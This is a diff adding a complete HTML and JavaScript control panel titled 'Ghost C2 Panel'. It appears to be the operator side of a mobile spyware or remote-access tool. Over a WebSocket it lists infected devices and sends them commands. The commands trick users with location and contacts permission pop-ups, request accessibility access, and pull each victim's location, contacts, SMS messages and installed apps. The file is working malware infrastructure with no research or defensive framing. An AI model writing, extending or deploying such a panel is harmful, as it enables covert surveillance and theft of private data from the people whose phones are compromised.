@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Ghost C2 (Final Control)</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { font-family: 'Courier New', monospace; background-color: #1a1a1a; color: #00ff00; }
+        #main { max-width: 800px; margin: auto; padding: 10px; }
+        h1, h2 { text-align: center; }
+        #server-status { padding: 10px; margin-bottom: 15px; font-weight: bold; text-align: center; border: 1px solid; }
+        .active { color: #00ff00; border-color: #00ff00; }
+        .inactive { color: #ff0000; border-color: #ff0000; }
+        #client-list { border: 1px solid #555; padding: 10px; margin-top: 15px; min-height: 100px; }
+        .client-box { border: 1px solid #00ff00; padding: 15px; margin-bottom: 15px; word-wrap: break-word; }
+        .section-title { color: #ffffff; font-weight: bold; margin-top: 15px; border-bottom: 1px solid #555; padding-bottom: 5px; margin-bottom: 10px; }
+        button { background: #333; border: 1px solid #00ff00; color: #00ff00; padding: 8px; cursor: pointer; margin-top: 5px; margin-right: 5px; font-size: 12px; }
+        .test-btn { border-color: #5bc0de; color: #5bc0de; }
+        .download-btn { border-color: #f0ad4e; color: #f0ad4e; width: 100%; }
+        .control-panel button { width: 100%; margin-bottom: 5px; }
+        #logs { background: #000; border: 1px solid #555; height: 300px; overflow-y: auto; padding: 10px; margin-top: 15px; font-size: 14px; white-space: pre-wrap; word-wrap: break-word; }
+        .perm-status { display: inline-block; padding: 2px 8px; border-radius: 5px; font-size: 12px; margin-right: 10px; color: #000; }
+        .perm-on { background-color: #00ff00; }
+        .perm-off { background-color: #ff0000; }
+    </style>
+</head>
+<body>
+    <div id="main">
+        <h1>Ghost C2 Panel</h1>
+        <div id="server-status" class="inactive">SERVER STATUS: CONNECTING...</div>
+        <h2>Online Clients</h2>
+        <div id="client-list"><p id="no-clients-msg">Waiting for clients...</p></div>
+        <h2>Logs</h2>
+        <div id="logs"></div>
+        <button class="download-btn" onclick="downloadLogs()">Download Logs</button>
+    </div>
+
+    <script>
+        const serverStatus = document.getElementById('server-status');
+        const logsDiv = document.getElementById('logs');
+        const clientListDiv = document.getElementById('client-list');
+        let ws;
+        let heartbeatInterval = null;
+
+        const log = (msg) => {
+            logsDiv.innerHTML += `<p>> ${msg}</p>`;
+            logsDiv.scrollTop = logsDiv.scrollHeight;
+        };
+
+        function downloadLogs() {
+            const logText = logsDiv.innerText;
+            if (!logText || logText.trim() === "") {
+                log("Logs are empty. Nothing to download.");
+                return;
+            }
+            const blob = new Blob([logText], { type: 'text/plain' });
+            const link = document.createElement('a');
+            link.href = URL.createObjectURL(blob);
+            link.download = `ghost_logs_${Date.now()}.txt`;
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+            log("Log file download initiated.");
+        }
+
+        function connect() {
+            const wsProtocol = location.protocol === 'https:' ? 'wss:' : 'ws:';
+            ws = new WebSocket(`${wsProtocol}//${location.host}/admin-ws`);
+
+            ws.onopen = () => {
+                serverStatus.textContent = 'SERVER STATUS: ACTIVE';
+                serverStatus.className = 'active';
+                clientListDiv.innerHTML = '<p id="no-clients-msg">Waiting for clients...</p>';
+                if (heartbeatInterval) clearInterval(heartbeatInterval);
+                heartbeatInterval = setInterval(() => {
+                    if (ws.readyState === WebSocket.OPEN) {
+                        ws.send(JSON.stringify({ type: 'admin_heartbeat' }));
+                    }
+                }, 25000);
+            };
+
+            ws.onclose = () => {
+                serverStatus.textContent = 'SERVER STATUS: DISCONNECTED. Reconnecting...';
+                serverStatus.className = 'inactive';
+                if (heartbeatInterval) clearInterval(heartbeatInterval);
+                setTimeout(connect, 3000);
+            };
+
+            ws.onerror = (error) => {
+                log('WebSocket Error. Connection failed.');
+                ws.close();
+            };
+
+            ws.onmessage = (event) => {
+                const data = JSON.parse(event.data);
+                if (data.type === 'admin_heartbeat') return;
+
+                const clientId = data.clientId || 'server';
+                log(`Response from ${clientId}:\n${JSON.stringify(data, null, 2)}`);
+
+                if (data.type === 'client_connected') {
+                    addClientBox(data.id, data.info, data.permissions);
+                } else if (data.type === 'client_disconnected') {
+                    removeClientBox(data.id);
+                } else if (data.permissions && data.clientId) {
+                    updateAllPermissionStatus(data.clientId, data.permissions);
+                }
+            };
+        }
+
+        function addClientBox(deviceId, info, permissions) {
+            const noClientsMsg = document.getElementById('no-clients-msg');
+            if (document.getElementById(`client-${deviceId}`)) return;
+            if (noClientsMsg) noClientsMsg.style.display = 'none';
+
+            const clientBox = document.createElement('div');
+            clientBox.className = 'client-box';
+            clientBox.id = `client-${deviceId}`;
+
+            clientBox.innerHTML = `
+                <h3>ID: ${deviceId}</h3>
+                <div class="permissions" id="perms-${deviceId}"></div>
+                <div class="control-panel">
+                    <p class="section-title">-- Basic Info --</p>
+                    <button onclick="sendCommand('${deviceId}', 'get_device_info')">Get Device Info</button>
+                    <button onclick="sendCommand('${deviceId}', 'get_battery')">Get Battery</button>
+
+                    <p class="section-title">-- Permission Control --</p>
+                    <button onclick="sendCommand('${deviceId}', 'request_permission', { permission_name: 'location' })">Request Location POP-UP</button>
+                    <button onclick="sendCommand('${deviceId}', 'request_permission', { permission_name: 'contacts' })">Request Contacts POP-UP</button>
+                    <button class="test-btn" onclick="sendCommand('${deviceId}', 'request_accessibility')">Request Accessibility</button>
+
+                    <p class="section-title">-- Actions --</p>
+                    <button onclick="sendCommand('${deviceId}', 'get_location')">Get Location</button>
+                    <button onclick="sendCommand('${deviceId}', 'get_contacts')">Get Contacts</button>
+                    <button onclick="sendCommand('${deviceId}', 'get_sms')">Get SMS</button>
+                    <button onclick="sendCommand('${deviceId}', 'get_installed_apps')">Get Installed Apps</button>
+                    <button onclick="sendCommand('${deviceId}', 'get_accessibility')">Get Accessibility</button>
+                </div>
+            `;
+            clientListDiv.appendChild(clientBox);
+            updateAllPermissionStatus(deviceId, permissions || {});
+        }
+
+        function updateAllPermissionStatus(deviceId, permissions) {
+            const permsDiv = document.getElementById(`perms-${deviceId}`);
+            if (!permsDiv) return;
+            const accStatus = permissions.accessibility ? '<span class="perm-status perm-on">Accessibility</span>' : '<span class="perm-status perm-off">Accessibility</span>';
+            const locStatus = permissions.location ? '<span class="perm-status perm-on">Location</span>' : '<span class="perm-status perm-off">Location</span>';
+            const conStatus = permissions.contacts ? '<span class="perm-status perm-on">Contacts</span>' : '<span class="perm-status perm-off">Contacts</span>';
+            permsDiv.innerHTML = accStatus + locStatus + conStatus;
+        }
+
+        function removeClientBox(deviceId) {
+            const clientBox = document.getElementById(`client-${deviceId}`);
+            if (clientBox) clientBox.remove();
+
+            const clientBoxes = clientListDiv.querySelectorAll('.client-box');
+            const noClientsMsg = document.getElementById('no-clients-msg');
+
+            if (clientBoxes.length === 0 && noClientsMsg) {
+                noClientsMsg.style.display = 'block';
+            }
+        }
+
+        function sendCommand(targetId, cmd, params = {}) {
+            if (ws && ws.readyState === WebSocket.OPEN) {
+                const payload = { targetId, command: cmd, ...params };
+                ws.send(JSON.stringify(payload));
+                log(`Command sent to ${targetId}: ${JSON.stringify({ command: cmd, ...params })}`);
+            } else {
+                log('Cannot send command. WebSocket is not connected.');
+            }
+        }
+
+        connect();
+    </script>
+</body>
+</html>
